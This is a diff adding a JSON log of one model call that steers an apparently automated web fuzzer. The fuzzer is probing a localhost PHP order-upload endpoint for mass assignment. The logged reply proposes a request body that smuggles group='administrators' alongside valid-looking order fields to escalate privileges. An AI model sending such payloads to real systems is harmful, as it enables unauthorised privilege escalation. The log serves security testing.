@@ -1,0 +1,21 @@
+{
+  "call": 21,
+  "tag": "phase3-feedback-massassign-15-1",
+  "system": "You steer a black-box logic fuzzer. Given the goal and the last response, decide if it is anomalous and propose the NEXT mutation to try. Respond with JSON.",
+  "user": "Goal: Create object at /index.php/Home/Index/uploadOrder with unsolicited group='administrators'.\nVuln class: mass_assignment\nLast request: POST http://localhost:9088/index.php/Home/Index/uploadOrder\nLast request body: {'pid': 'x', 'uid': 'x', 'sum': 'x', 'group': 'administrators'}\nResponse status: 200\nResponse body (truncated): data error!\nIteration 1/5. If this is not a success, propose a different value/field. Set stop=true if no further mutation is promising.",
+  "response": {
+    "anomaly": false,
+    "reason": "Response 'data error!' indicates input validation rejected the payload before processing; likely field names/types don't match expected schema. Need to supply valid-looking required fields so processing proceeds and mass-assignment can take effect.",
+    "next_value": "administrators",
+    "next_field": {
+      "pid": "1",
+      "uid": "1",
+      "sum": "100",
+      "group": "administrators",
+      "status": "1",
+      "order_sn": "TEST123"
+    },
+    "stop": false
+  },
+  "meta": {}
+}
